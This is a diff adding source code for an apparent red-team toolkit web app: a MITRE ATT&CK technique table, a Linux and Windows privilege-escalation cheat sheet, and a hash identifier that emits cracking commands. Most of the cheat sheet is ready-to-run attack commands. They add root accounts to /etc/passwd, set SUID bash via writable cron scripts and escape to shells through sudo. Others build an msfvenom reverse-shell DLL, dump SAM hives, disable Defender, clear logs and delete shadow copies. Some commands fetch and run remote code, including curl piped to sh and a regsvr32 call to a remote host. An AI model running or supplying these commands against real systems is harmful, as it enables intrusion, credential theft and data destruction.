+    {id:"T1059",name:"Command & Scripting Interpreter",desc:"PowerShell, Bash, Python, cmd.exe, WScript, cscript.",tools:["PowerShell Empire","Sliver","meterpreter","Cobalt Strike"]},
+    {id:"T1203",name:"Exploit for Client Execution",desc:"Browser exploits, Office macros, PDF exploits.",tools:["BeEF","Metasploit browser exploits","malicious Office docs"]},
+    {id:"T1047",name:"WMI",desc:"Windows Management Instrumentation for lateral exec.",tools:["wmiexec.py","Invoke-WMIMethod","CrackMapExec --exec-method wmiexec"]},
+    {id:"T1053",name:"Scheduled Task/Job",desc:"Cron jobs, schtasks for execution or persistence.",tools:["schtasks","crontab","at command","systemd timers"]},
+    {id:"T1569",name:"System Services",desc:"Abuse system services or create new malicious ones.",tools:["sc.exe","service manager","Metasploit service modules"]},
+    {id:"T1106",name:"Native API",desc:"Interact directly with Windows API for execution.",tools:["Metasploit","custom shellcode","reflective DLL injection"]},
+  ]},
+  {id:"TA0003",name:"Persistence",color:"#ff8c00",desc:"Maintain foothold across restarts.",techniques:[
+    {id:"T1547",name:"Boot/Logon Autostart",desc:"Registry Run keys, startup folder, LSASS drivers.",tools:["reg.exe","Metasploit persistence","PowerSploit"]},
+    {id:"T1053",name:"Scheduled Task Persistence",desc:"Cron jobs and scheduled tasks for persistent execution.",tools:["schtasks /Create","crontab -e","systemd service"]},
+    {id:"T1136",name:"Create Account",desc:"Local/domain accounts as persistent backdoors.",tools:["net user hacker P@ss /add","New-LocalUser","Add-ADGroupMember"]},
+    {id:"T1505",name:"Server Software Component",desc:"Web shells, database procedures, IIS modules.",tools:["webshells (china chopper)","SQLMap --os-shell","meterpreter web shell"]},
+    {id:"T1543",name:"Create/Modify System Process",desc:"systemd units, Windows services, init scripts.",tools:["sc.exe create","systemctl enable","New-Service"]},
+    {id:"T1098",name:"Account Manipulation",desc:"SSH keys, additional privileges, token theft.",tools:["ssh-keygen","usermod","SeImpersonatePrivilege"]},
+  ]},
+  {id:"TA0004",name:"Privilege Escalation",color:"#ff4488",desc:"Gain higher-level permissions.",techniques:[
+    {id:"T1548",name:"Abuse Elevation Control",desc:"UAC bypass, sudo exploitation, SUID abuse.",tools:["UACME","LinPEAS","WinPEAS","PrintSpoofer","GodPotato"]},
+    {id:"T1068",name:"Exploitation for PrivEsc",desc:"Exploit kernel/software vulns for elevated access.",tools:["linux-exploit-suggester","Windows Exploit Suggester","Metasploit local_exploit_suggester"]},
+    {id:"T1134",name:"Access Token Manipulation",desc:"Token impersonation, token theft, Potato attacks.",tools:["Incognito (meterpreter)","PrintSpoofer","GodPotato","JuicyPotato"]},
+    {id:"T1484",name:"Domain Policy Modification",desc:"Modify GPOs for privilege escalation in AD.",tools:["BloodHound","PowerView","SharpGPOAbuse","GPO abuse"]},
+    {id:"T1611",name:"Escape to Host",desc:"Break out of containers to host OS.",tools:["CDK","docker.sock abuse","privileged container escape"]},
+  ]},
+  {id:"TA0005",name:"Defense Evasion",color:"#9b59b6",desc:"Avoid detection by security tools.",techniques:[
+    {id:"T1055",name:"Process Injection",desc:"Inject code into legitimate processes.",tools:["meterpreter inject","Cobalt Strike","Sliver","Donut"]},
+    {id:"T1027",name:"Obfuscated Files",desc:"Encoding, encryption, packing of malicious content.",tools:["Invoke-Obfuscation","Veil","msfvenom encoders","Nimbo-C2"]},
+    {id:"T1562",name:"Impair Defenses",desc:"Disable AV, EDR, Windows Defender, audit logging.",tools:["Set-MpPreference -DisableRealtimeMonitoring $true","wevtutil","Invoke-AMSI-Bypass"]},
+    {id:"T1070",name:"Indicator Removal",desc:"Clear event logs, delete files, remove artifacts.",tools:["wevtutil cl Security","history -c && rm ~/.bash_history","timestomp"]},
+    {id:"T1218",name:"System Binary Proxy Execution",desc:"LOLBins: certutil, mshta, regsvr32, rundll32.",tools:["LOLBAS","certutil -decode","mshta.exe","regsvr32 /s /n /u /i:http://IP payload.dll scrobj.dll"]},
+    {id:"T1036",name:"Masquerading",desc:"Rename/disguise malicious files as legitimate.",tools:["renamed executables","parent process spoofing"]},
+  ]},
+  {id:"TA0006",name:"Credential Access",color:"#00d4ff",desc:"Steal credentials for access.",techniques:[
+    {id:"T1003",name:"OS Credential Dumping",desc:"LSASS memory, SAM, NTDS.dit, /etc/shadow.",tools:["Mimikatz sekurlsa::logonpasswords","secretsdump.py","procdump + Mimikatz","LaZagne"]},
+    {id:"T1558",name:"Steal/Forge Kerberos Tickets",desc:"Kerberoasting, AS-REP roasting, Golden/Silver tickets.",tools:["Rubeus","GetUserSPNs.py","GetNPUsers.py","Mimikatz kerberos::"]},
+    {id:"T1557",name:"Adversary-in-the-Middle",desc:"ARP/LLMNR poisoning to intercept credentials.",tools:["Responder","Bettercap","ntlmrelayx.py","ettercap"]},
+    {id:"T1110",name:"Brute Force",desc:"Password spraying, stuffing, dictionary attacks.",tools:["Hydra","CrackMapExec","Burp Intruder","spray","kerbrute"]},
+    {id:"T1552",name:"Unsecured Credentials",desc:"Creds in files, registry, env vars, code repos.",tools:["LinPEAS","WinPEAS","truffleHog","gitleaks","LaZagne"]},
+    {id:"T1528",name:"Steal Application Token",desc:"OAuth tokens, API keys, session tokens.",tools:["Browser cookie theft","BeEF","mitmproxy","evilginx2"]},
+  ]},
+  {id:"TA0007",name:"Discovery",color:"#2ecc71",desc:"Learn about target environment.",techniques:[
+    {id:"T1082",name:"System Information Discovery",desc:"OS version, hostname, hardware, patch level.",tools:["systeminfo","uname -a","hostnamectl","WinPEAS","LinPEAS"]},
+    {id:"T1083",name:"File and Directory Discovery",desc:"Find sensitive files: configs, keys, passwords.",tools:["find / -name '*.key'","dir /s /b","LinPEAS file checks"]},
+    {id:"T1046",name:"Network Service Discovery",desc:"Port scan internal network from foothold.",tools:["nmap via proxychains","CrackMapExec","massscan","Nessus"]},
+    {id:"T1018",name:"Remote System Discovery",desc:"Enumerate other hosts in network.",tools:["arp-scan","nbtscan","CrackMapExec","BloodHound computers"]},
+    {id:"T1087",name:"Account Discovery",desc:"Local users, domain users, groups, service accounts.",tools:["net user /domain","Get-ADUser","BloodHound","PowerView"]},
+    {id:"T1482",name:"Domain Trust Discovery",desc:"AD forest and domain trust relationships.",tools:["Get-DomainTrust","nltest /domain_trusts","BloodHound"]},
+  ]},
+  {id:"TA0008",name:"Lateral Movement",color:"#ff9800",desc:"Move through target environment.",techniques:[
+    {id:"T1021",name:"Remote Services",desc:"SSH, RDP, WinRM, VNC, SMB for lateral movement.",tools:["psexec.py","wmiexec.py","evil-winrm","smbexec.py","sshpass"]},
+    {id:"T1550",name:"Use Alternate Auth Material",desc:"Pass-the-Hash, Pass-the-Ticket, Overpass-the-Hash.",tools:["CrackMapExec","Mimikatz","Rubeus","Impacket"]},
+    {id:"T1080",name:"Taint Shared Content",desc:"Modify shared files/scripts to execute on other hosts.",tools:["writable share exploitation","DLL planting in shares"]},
+    {id:"T1534",name:"Internal Spearphishing",desc:"Phish from compromised internal accounts.",tools:["Outlook rule abuse","compromised email accounts"]},
+  ]},
+  {id:"TA0009",name:"Collection",color:"#4488ff",desc:"Gather data of interest.",techniques:[
+    {id:"T1005",name:"Data from Local System",desc:"Sensitive files, databases, documents.",tools:["find","meterpreter download","PowerShell","robocopy"]},
+    {id:"T1039",name:"Data from Network Share",desc:"Collect from SMB/NFS shares.",tools:["smbmap","CrackMapExec spider","net use","smbclient"]},
+    {id:"T1114",name:"Email Collection",desc:"Microsoft Exchange, Outlook, webmail.",tools:["MailSniper","ruler","exchange PowerShell"]},
+    {id:"T1056",name:"Input Capture",desc:"Keylogging, clipboard capture, credential API hooks.",tools:["meterpreter keyscan_start","BeEF keylogger","PowerShell clipboard"]},
+  ]},
+  {id:"TA0010",name:"Exfiltration",color:"#00c864",desc:"Steal data from the network.",techniques:[
+    {id:"T1048",name:"Exfil Over Alt Protocol",desc:"DNS tunneling, ICMP, HTTPS covert channel.",tools:["dnscat2","iodine","icmpexfil","curl HTTPS POST"]},
+    {id:"T1041",name:"Exfil Over C2 Channel",desc:"Data over existing command-and-control channel.",tools:["meterpreter download","Sliver","Empire"]},
+    {id:"T1567",name:"Exfil Over Web Service",desc:"Dropbox, Google Drive, Pastebin, GitHub.",tools:["curl","PowerShell WebClient","rclone"]},
+  ]},
+  {id:"TA0040",name:"Impact",color:"#ff3b3b",desc:"Manipulate, interrupt, or destroy systems.",techniques:[
+    {id:"T1486",name:"Data Encrypted for Impact",desc:"Ransomware — encrypt files to extort payment.",tools:["N/A — document for awareness only"]},
+    {id:"T1490",name:"Inhibit System Recovery",desc:"Delete shadow copies, disable backups.",tools:["vssadmin delete shadows","wbadmin delete catalog"]},
+    {id:"T1498",name:"Network Denial of Service",desc:"Flood/amplification attacks against targets.",tools:["hping3","slowloris","LOIC — for authorized load testing only"]},
+    {id:"T1496",name:"Resource Hijacking",desc:"Cryptocurrency mining, compute abuse.",tools:["XMRig (cryptominer awareness)"]},
+  ]},
+];
+
+/* ══════════════════════════ PRIVESC DATA ══════════════════════════ */
+const PRIVESC={
+linux:[
+  {cat:"Automated Enumeration",ico:"⚡",checks:[
+    {name:"LinPEAS (most comprehensive)",tip:"Always start with LinPEAS — covers everything.",cmd:"curl -L https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh | sh"},
+    {name:"Linux Exploit Suggester",tip:"Finds kernel exploits for current version.",cmd:"curl -L https://raw.githubusercontent.com/mzet-/linux-exploit-suggester/master/linux-exploit-suggester.sh | bash"},
+    {name:"pspy — process spy",tip:"Catches cron jobs running as root without root.",cmd:"./pspy64  # Download: github.com/DominicBreuker/pspy"},
+  ]},
+  {cat:"SUID / SGID Binaries",ico:"🔴",checks:[
+    {name:"Find all SUID binaries",tip:"Check each result on GTFOBins.github.io",cmd:"find / -perm -4000 -type f 2>/dev/null"},
+    {name:"Find SGID binaries",tip:"Same approach as SUID.",cmd:"find / -perm -2000 -type f 2>/dev/null"},
+    {name:"SUID bash exploit",tip:"If /bin/bash has SUID: instant root shell.",cmd:"bash -p"},
+    {name:"SUID find exploit (GTFOBins)",tip:"If 'find' has SUID bit set.",cmd:"find . -exec /bin/sh -p \\; -quit"},
+    {name:"SUID vim exploit",tip:"If vim has SUID.",cmd:"vim -c ':python import os; os.execl(\"/bin/sh\", \"sh\", \"-pc\", \"reset; exec sh -p\")'"},
+    {name:"SUID cp exploit",tip:"Copy /etc/passwd and add root user.",cmd:"echo 'root2::0:0::/root:/bin/bash' > /tmp/root2\ncp /tmp/root2 /etc/passwd\nsu root2"},
+  ]},
+  {cat:"Sudo Permissions",ico:"🟡",checks:[
+    {name:"Check sudo permissions",tip:"Look for NOPASSWD, (ALL), and specific binary allowances.",cmd:"sudo -l"},
+    {name:"Sudo shell spawn",tip:"Works if /bin/bash or /bin/sh is in sudoers.",cmd:"sudo /bin/bash"},
+    {name:"Sudo vim shell escape",tip:"Vim spawns shell via :!sh",cmd:"sudo vim -c ':!sh'"},
+    {name:"Sudo python escape",tip:"Works with python2/python3 in sudo.",cmd:"sudo python3 -c 'import os; os.system(\"/bin/bash\")'"},
+    {name:"Sudo less escape",tip:"In less pager, type !sh then Enter.",cmd:"sudo less /etc/passwd\n# Then type: !sh"},
+    {name:"Sudo LD_PRELOAD privesc",tip:"Requires env_keep+=LD_PRELOAD in sudoers.",cmd:"# 1. gcc -o /tmp/evil.so -shared -fPIC -nostartfiles evil.c\n# 2. sudo LD_PRELOAD=/tmp/evil.so /allowed/binary"},
+  ]},
+  {cat:"Cron Jobs",ico:"⏰",checks:[
+    {name:"Check crontab files",tip:"Look for scripts writable by current user.",cmd:"cat /etc/crontab; ls -la /etc/cron.*; crontab -l"},
+    {name:"Monitor with pspy",tip:"Catches scheduled root processes without root.",cmd:"./pspy64 -pf -i 1000"},
+    {name:"Exploit writable cron script",tip:"Wait for cron to execute, then run: bash -p",cmd:"echo 'chmod +s /bin/bash' >> /path/to/cron-script.sh\n# Wait for cron, then: bash -p"},
+    {name:"PATH abuse via cron",tip:"If cron calls a script without full path.",cmd:"echo '/bin/bash -p' > /tmp/exploited_cmd\nchmod +x /tmp/exploited_cmd\nexport PATH=/tmp:$PATH"},
+  ]},
+  {cat:"File Permissions",ico:"📁",checks:[
+    {name:"Writable /etc/passwd",tip:"Add a root user directly.",cmd:"echo 'hacker::0:0:hacker:/root:/bin/bash' >> /etc/passwd\nsu hacker"},
+    {name:"World-writable files",tip:"Find scripts executed by privileged users.",cmd:"find / -writable -not -path '/proc/*' -not -path '/sys/*' -type f 2>/dev/null"},
+    {name:"Writable directories in PATH",tip:"Plant malicious binaries.",cmd:"find / -writable -type d 2>/dev/null | grep -E '(bin|sbin|usr)'"},
+    {name:"Readable /etc/shadow",tip:"Crack with Hashcat mode 1800.",cmd:"cat /etc/shadow\nhashcat -m 1800 shadow_hash.txt rockyou.txt"},
+  ]},
+  {cat:"Linux Capabilities",ico:"🔧",checks:[
+    {name:"Find all capabilities",tip:"cap_setuid and cap_dac_override are critical.",cmd:"getcap -r / 2>/dev/null"},
+    {name:"Python cap_setuid exploit",tip:"Python with cap_setuid+ep = instant root.",cmd:"python3 -c 'import os; os.setuid(0); os.system(\"/bin/bash\")'"},
+    {name:"Perl cap_setuid exploit",tip:"Same concept as python.",cmd:"perl -e 'use POSIX qw(setuid); POSIX::setuid(0); exec \"/bin/bash\";'"},
+    {name:"openssl cap_read exploit",tip:"openssl with cap_dac_read_search = read any file.",cmd:"openssl enc -in /etc/shadow"},
+  ]},
+  {cat:"NFS No_root_squash",ico:"📡",checks:[
+    {name:"Check NFS exports",tip:"no_root_squash means root on client = root on share.",cmd:"cat /etc/exports"},
+    {name:"Mount NFS from attacker",tip:"Run from attacker machine as root.",cmd:"showmount -e <victim_IP>\nmount -t nfs <victim_IP>:/share /mnt/nfs"},
+    {name:"Exploit no_root_squash",tip:"Root on attacker → SUID bash on share.",cmd:"# On attacker (as root):\ncp /bin/bash /mnt/nfs/rootbash && chmod +s /mnt/nfs/rootbash\n# On victim:\n/mnt/nfs/rootbash -p"},
+  ]},
+],
+windows:[
+  {cat:"Automated Enumeration",ico:"⚡",checks:[
+    {name:"WinPEAS (most comprehensive)",tip:"Always run WinPEAS first — finds everything.",cmd:"winpeas.exe cmd fast\n# Or: winpeas.exe > C:\\Temp\\winpeas_output.txt"},
+    {name:"PowerUp (PowerSploit)",tip:"PowerShell-based Windows privesc checker.",cmd:"Import-Module PowerUp.ps1\nInvoke-AllChecks"},
+    {name:"Seatbelt",tip:".NET situational awareness checks.",cmd:"Seatbelt.exe -group=all"},
+  ]},
+  {cat:"Service Misconfigurations",ico:"🔴",checks:[
+    {name:"Unquoted service paths",tip:"Space in path + no quotes → plant executable in path.",cmd:'wmic service get name,pathname | findstr /i "c:\\" | findstr /iv "system32"'},
+    {name:"Weak service DACL",tip:"SERVICE_CHANGE_CONFIG or SERVICE_ALL_ACCESS = privesc.",cmd:"accesschk.exe /accepteula -uwcqv *\n# PowerUp: Get-ModifiableService"},
+    {name:"Writable service binary",tip:"Replace the executable the service runs.",cmd:"sc qc <service_name>\n# Find binary path, replace with malicious exe\nsc stop <svc> && sc start <svc>"},
+    {name:"PowerUp automate all",tip:"Checks all service misconfigs automatically.",cmd:"Invoke-AllChecks | Out-File -FilePath C:\\Temp\\checks.txt"},
+  ]},
+  {cat:"Registry & Autorun",ico:"🟡",checks:[
+    {name:"AlwaysInstallElevated",tip:"If set to 1 in both HKLM and HKCU = instant SYSTEM.",cmd:"reg query HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated\nreg query HKCU\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated\n# Exploit: msiexec /quiet /qn /i malicious.msi"},
+    {name:"Writable autorun paths",tip:"Scripts that run as admin at boot.",cmd:"reg query HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\n# Check if writable: icacls <exe_path>"},
+    {name:"Registry credential search",tip:"Stored passwords in registry.",cmd:"reg query HKLM /f password /t REG_SZ /s\nreg query HKCU /f password /t REG_SZ /s"},
+  ]},
+  {cat:"Token Impersonation",ico:"🎭",checks:[
+    {name:"Check token privileges",tip:"SeImpersonatePrivilege or SeAssignPrimaryToken = Potato attacks.",cmd:"whoami /priv"},
+    {name:"PrintSpoofer (Win10/2019+)",tip:"Escalate from IIS/service account to SYSTEM.",cmd:"PrintSpoofer.exe -i -c cmd.exe"},
+    {name:"GodPotato (2012-2022)",tip:"Works across Windows Server 2012 through 2022.",cmd:"GodPotato.exe -cmd \"cmd /c whoami > C:\\Temp\\out.txt\""},
+    {name:"JuicyPotato (older systems)",tip:"For Windows ≤ Server 2016.",cmd:"JuicyPotato.exe -l 1337 -p c:\\windows\\system32\\cmd.exe -t * -c {CLSID}"},
+    {name:"RoguePotato",tip:"Alternative Potato when others fail.",cmd:"RoguePotato.exe -r <attacker_IP> -e \"cmd.exe /c command\""},
+  ]},
+  {cat:"Scheduled Tasks",ico:"⏰",checks:[
+    {name:"List scheduled tasks",tip:"Find tasks running as SYSTEM with writable scripts.",cmd:"schtasks /query /fo LIST /v | findstr /i 'task name run as task to run'"},
+    {name:"Check task script permissions",tip:"If writable, replace content with payload.",cmd:"icacls C:\\path\\to\\task-script.bat"},
+    {name:"Exploit writable task",tip:"Add payload to the script the task runs.",cmd:"echo C:\\Temp\\payload.exe >> C:\\task-script.bat"},
+  ]},
+  {cat:"DLL Hijacking",ico:"🔌",checks:[
+    {name:"Find missing DLLs (ProcMon)",tip:"Filter: Result=NAME NOT FOUND AND Path ends with .dll",cmd:"# Use Sysinternals Process Monitor\n# Set filter: Result is NAME NOT FOUND"},
+    {name:"Check DLL search order",tip:"App dir → System32 → System → Windows → %PATH%",cmd:"# Place malicious DLL earlier in the search order"},
+    {name:"Compile malicious DLL",tip:"DLL must export same functions as legitimate one.",cmd:"msfvenom -p windows/x64/shell_reverse_tcp LHOST=IP LPORT=4444 -f dll > evil.dll"},
+  ]},
+  {cat:"Stored Credentials",ico:"🔑",checks:[
+    {name:"Windows Credential Manager",tip:"May have saved RDP, web, or domain credentials.",cmd:"cmdkey /list\nvaultcmd /listcreds:\"Windows Credentials\" /persona:Microsoft"},
+    {name:"PowerShell history",tip:"Commands typed in PowerShell — often has creds.",cmd:"type %APPDATA%\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt"},
+    {name:"Find password files",tip:"Search for config files with passwords.",cmd:"findstr /si password *.xml *.ini *.txt *.config *.yml 2>nul"},
+    {name:"SAM database dump",tip:"Local hashes — requires SYSTEM or Shadow Volume.",cmd:"reg save HKLM\\SAM C:\\Temp\\sam.hive\nreg save HKLM\\SYSTEM C:\\Temp\\sys.hive\n# Then on attacker: secretsdump.py -sam sam.hive -system sys.hive LOCAL"},
+  ]},
+]};
+
+/* ══════════════════════════ UTILITIES ══════════════════════════ */
+const gid=()=>Math.random().toString(36).substr(2,9);
+const Sess={
+  get(){try{return JSON.parse(localStorage.getItem("rt_s")||"null")}catch{return null}},
+  set(d){localStorage.setItem("rt_s",JSON.stringify(d))},
+  clear(){localStorage.removeItem("rt_s")}
+};
+const hashPw=async pw=>{
+  const b=await crypto.subtle.digest("SHA-256",new TextEncoder().encode(pw));
+  return Array.from(new Uint8Array(b)).map(x=>x.toString(16).padStart(2,"0")).join("");
+};
+const trialLeft=u=>Math.max(0,(u?.trialDays||ENV.FREE_TRIAL_DAYS||30)-Math.floor((Date.now()-(u?.trialStart||Date.now()))/864e5));
+const copy=txt=>{navigator.clipboard.writeText(txt).then(()=>window.__toast("Copied!","s"));};
+/* ══ TOAST SYSTEM ══ */
+function Toasts(){
+  const[ts,setTs]=useState([]);
+  useEffect(()=>{
+    window.__toast=(m,t="i",d=2500)=>{
+      const id=gid();setTs(p=>[...p,{id,m,t}]);
+      setTimeout(()=>setTs(p=>p.filter(x=>x.id!==id)),d);
+    };
+  },[]);
+  return(
+    <div className="tw">
+      {ts.map(t=>(
+        <div key={t.id} className={`toast ${t.t}`}>
+          <span>{t.t==="s"?"✅":t.t==="e"?"❌":"ℹ️"}</span>
+          <span style={{flex:1,lineHeight:1.4}}>{t.m}</span>
+          <button style={{background:"none",border:"none",cursor:"pointer",color:"var(--text3)",fontSize:"14px"}}
+            onClick={()=>setTs(p=>p.filter(x=>x.id!==t.id))}>✕</button>
+        </div>
+      ))}
+    </div>
+  );
+}
+
+/* ══ MODAL WRAPPER ══ */
+function Modal({title,children,onClose,footer,wide}){
+  return(
+    <div className="ovl" onClick={e=>e.currentTarget===e.target&&onClose()}>
+      <div className="modal" style={wide?{maxWidth:780}:{}}>
+        <div className="modal-hd">
+          <span className="modal-ti">{title}</span>
+          <button className="modal-x" onClick={onClose}>✕</button>
+        </div>
+        <div className="modal-bd">{children}</div>
+        {footer&&<div className="modal-ft">{footer}</div>}
+      </div>
+    </div>
+  );
+}
+
+/* ══════════════════════════════════════════════════
+   TAB 1: HASH ANALYZER
+══════════════════════════════════════════════════ */
+function HashPage(){
+  const[input,setInput]=useState("");
+  const[result,setResult]=useState(null);
+  const[genTxt,setGenTxt]=useState("");
+  const[genRes,setGenRes]=useState(null);
+
+  const PATTERNS=[
+    {name:"MD5",re:/^[a-f0-9]{32}$/i,hc:"-m 0",john:"--format=raw-md5",note:""},
+    {name:"NTLM (Windows)",re:/^[a-f0-9]{32}$/i,hc:"-m 1000",john:"--format=NT",note:"Same length as MD5. Used by Windows auth."},
+    {name:"LM Hash",re:/^[a-f0-9]{32}$/i,hc:"-m 3000",john:"--format=lm",note:"Weak Windows legacy hash. Max 14 chars, UPPERCASE."},
+    {name:"SHA-1",re:/^[a-f0-9]{40}$/i,hc:"-m 100",john:"--format=raw-sha1",note:""},
+    {name:"SHA-256",re:/^[a-f0-9]{64}$/i,hc:"-m 1400",john:"--format=raw-sha256",note:""},
+    {name:"SHA-384",re:/^[a-f0-9]{96}$/i,hc:"-m 10800",john:"--format=raw-sha384",note:""},
+    {name:"SHA-512",re:/^[a-f0-9]{128}$/i,hc:"-m 1700",john:"--format=raw-sha512",note:""},
+    {name:"NTLMv2",re:/^[a-z0-9._-]+::[A-Z0-9]+:[a-f0-9]{16}:[a-f0-9]{32}:[a-f0-9]+$/i,hc:"-m 5600",john:"--format=netntlmv2",note:"Captured via Responder/LLMNR poisoning."},
+    {name:"NTLMv1",re:/^[a-z0-9._-]+::[A-Z0-9]+:[a-f0-9]{48}:[a-f0-9]{48}:[a-f0-9]{16}$/i,hc:"-m 5500",john:"--format=netntlm",note:"Older Windows auth. Less common."},
+    {name:"bcrypt",re:/^\$2[aby]?\$\d{2}\$[./A-Za-z0-9]{53}$/,hc:"-m 3200",john:"--format=bcrypt",note:"$2a$, $2b$, $2y$ prefix. Very slow to crack."},
+    {name:"sha512crypt ($6$)",re:/^\$6\$[./A-Za-z0-9]{1,16}\$[./A-Za-z0-9]{86}$/,hc:"-m 1800",john:"--format=sha512crypt",note:"Linux /etc/shadow. Standard since ~2008."},
+    {name:"sha256crypt ($5$)",re:/^\$5\$[./A-Za-z0-9]{1,16}\$[./A-Za-z0-9]{43}$/,hc:"-m 7400",john:"--format=sha256crypt",note:"Linux /etc/shadow SHA-256 variant."},
+    {name:"md5crypt ($1$)",re:/^\$1\$[./A-Za-z0-9]{1,8}\$[./A-Za-z0-9]{22}$/,hc:"-m 500",john:"--format=md5crypt",note:"Older Linux/BSD shadow format."},
+    {name:"Apache MD5 ($apr1$)",re:/^\$apr1\$[./A-Za-z0-9]{1,8}\$[./A-Za-z0-9]{22}$/,hc:"-m 1600",john:"--format=md5crypt-long",note:"Apache .htpasswd MD5 format."},
+    {name:"Kerberos 5 TGS (Kerberoast)",re:/^\$krb5tgs\$23\$.+/,hc:"-m 13100",john:"--format=krb5tgs",note:"Output from Kerberoasting. Target service accounts."},
+    {name:"Kerberos 5 AS-REP (AS-REP Roast)",re:/^\$krb5asrep\$23\$.+/,hc:"-m 18200",john:"--format=krb5asrep",note:"Output from AS-REP roasting (pre-auth disabled)."},
+    {name:"MySQL 4.x",re:/^[a-f0-9]{16}$/i,hc:"-m 200",john:"--format=mysql",note:"Old MySQL. 16 hex chars."},
+    {name:"MySQL 5.x SHA-1",re:/^\*[A-F0-9]{40}$/,hc:"-m 300",john:"--format=mysql-sha1",note:"Modern MySQL. Starts with *."},
+    {name:"MSSQL 2000",re:/^0x0100[a-f0-9]{88}$/i,hc:"-m 131",john:"--format=mssql",note:"MSSQL Server 2000."},
+    {name:"MSSQL 2005+",re:/^0x0100[a-f0-9]{88}$/i,hc:"-m 132",john:"--format=mssql05",note:"MSSQL Server 2005 and later."},
+    {name:"Django SHA-1",re:/^sha1\$[a-z0-9]+\$[a-f0-9]{40}$/i,hc:"-m 124",john:"--format=django",note:"Django framework SHA-1 hash."},
+    {name:"Django bcrypt",re:/^bcrypt\$\$2[abxy]?\$\d+\$.{53}$/,hc:"-m 3200",john:"--format=bcrypt",note:"Django bcrypt hash."},
+    {name:"WPA/WPA2 (hc22000)",re:/^[a-f0-9]{32}\*[a-f0-9:]+\*[a-f0-9:]+\*/i,hc:"-m 22000",john:"N/A",note:"Use: hcxpcapngtool to convert .pcap first."},
+    {name:"HMAC-SHA1",re:/^[a-f0-9]{40}$/i,hc:"-m 160",john:"--format=hmac-sha1",note:"Keyed-hash. Requires salt/key."},
+    {name:"SHA3-256",re:/^[a-f0-9]{64}$/i,hc:"-m 17300",john:"--format=raw-sha3-256",note:""},
+    {name:"Base64 (not a hash)",re:/^[A-Za-z0-9+/]+=*$/,hc:"N/A",john:"N/A",note:"This is encoding, not a hash! Decode: echo '...' | base64 -d"},
+  ];
+
+  const identify=()=>{
+    const h=input.trim();
+    if(!h){window.__toast("Enter a hash to identify","e");return;}
+    const entropy=()=>{
+      const f={};for(const c of h)f[c]=(f[c]||0)+1;
+      let e=0;const n=h.length;
+      for(const k in f){const p=f[k]/n;e-=p*Math.log2(p);}
+      return e.toFixed(2);
+    };
+    const matches=PATTERNS.filter(p=>p.re.test(h));
+    // Deduplicate by name
+    const seen=new Set();
+    const unique=matches.filter(m=>{if(seen.has(m.name))return false;seen.add(m.name);return true;});
+    setResult({hash:h,len:h.length,bits:h.length*4,entropy:entropy(),matches:unique});
+  };
+
+  const genHashes=async()=>{
+    if(!genTxt.trim()){window.__toast("Enter text first","e");return;}
+    const enc=new TextEncoder().encode(genTxt);
+    const r={};
+    for(const[n,a]of[["SHA-1","SHA-1"],["SHA-256","SHA-256"],["SHA-384","SHA-384"],["SHA-512","SHA-512"]]){
+      const buf=await crypto.subtle.digest(a,enc);
+      r[n]=Array.from(new Uint8Array(buf)).map(b=>b.toString(16).padStart(2,"0")).join("");
+    }
+    r["Base64"]=btoa(unescape(encodeURIComponent(genTxt)));
+    r["Base64 URL"]=btoa(unescape(encodeURIComponent(genTxt))).replace(/\+/g,"-").replace(/\//g,"_").replace(/=/g,"");
+    r["Hex"]=Array.from(enc).map(b=>b.toString(16).padStart(2,"0")).join("");
+    r["ROT13"]=genTxt.replace(/[a-zA-Z]/g,c=>{const b=c<='Z'?65:97;return String.fromCharCode(((c.charCodeAt(0)-b+13)%26)+b);});
+    r["URL Encoded"]=encodeURIComponent(genTxt);
+    setGenRes(r);
+  };
+
+  return(
+    <div className="pg">
+      <div className="pg-title">🔐 HASH ANALYZER</div>
+      <div className="pg-sub">Identify unknown hashes by pattern, length and entropy. Get exact Hashcat/John cracking commands. Generate SHA/MD5/Base64 from any text.</div>
+      <div className="g2">
+        <div>
+          <div className="card">
+            <div className="card-hd">🔍 Hash Identifier</div>
+            <div className="lbl">PASTE ANY HASH</div>
+            <textarea className="inp ta" style={{minHeight:90,marginBottom:10}}
+              placeholder="Paste hash here: MD5, SHA-1, NTLM, NTLMv2, bcrypt, Kerberoast ticket, WPA handshake..."
+              value={input} onChange={e=>setInput(e.target.value)}/>
+            <button className="btn ba" style={{width:"100%"}} onClick={identify}>🔍 IDENTIFY HASH</button>
+          </div>
+          {result&&(
+            <div className="card">
+              <div className="card-hd">📊 Analysis</div>
+              <div style={{display:"flex",gap:"8px",marginBottom:14,flexWrap:"wrap"}}>
+                {[["Length",result.len,"var(--accent)"],["Bits",result.bits,"#4488ff"],["Entropy",result.entropy,"#ff8c00"]].map(([l,v,c])=>(
+                  <div key={l} style={{flex:1,textAlign:"center",background:"rgba(0,255,136,.05)",border:"1px solid var(--border)",borderRadius:"7px",padding:"10px"}}>
+                    <div style={{fontFamily:"'Rajdhani',sans-serif",fontSize:"20px",fontWeight:700,color:c}}>{v}</div>
+                    <div style={{fontSize:"9px",color:"var(--text3)",letterSpacing:"1px"}}>{l}</div>
+                  </div>
+                ))}
+              </div>
+              {result.matches.length===0
+                ?<div style={{color:"var(--text3)",textAlign:"center",padding:"14px",fontSize:"13px"}}>❓ No common pattern matched. May be custom, truncated, or proprietary.</div>
+                :result.matches.slice(0,5).map((m,i)=>(
+                  <div key={i} style={{background:"rgba(0,0,0,.2)",border:"1px solid var(--border)",borderRadius:"8px",padding:"12px",marginBottom:"8px"}}>
+                    <div style={{fontFamily:"'Rajdhani',sans-serif",fontSize:"15px",fontWeight:700,color:"var(--accent)",marginBottom:"4px"}}>{m.name}</div>
+                    {m.note&&<div style={{fontSize:"11px",color:"#ffaa00",marginBottom:"6px",background:"rgba(255,170,0,.06)",padding:"4px 8px",borderRadius:"4px"}}>ℹ️ {m.note}</div>}
+                    <div className="lbl">HASHCAT COMMAND</div>
+                    <div className="mono-out" onClick={()=>copy(`hashcat ${m.hc} hash.txt rockyou.txt`)}>{`hashcat ${m.hc} hash.txt rockyou.txt`}</div>
+                    <div className="lbl" style={{marginTop:6}}>JOHN THE RIPPER</div>
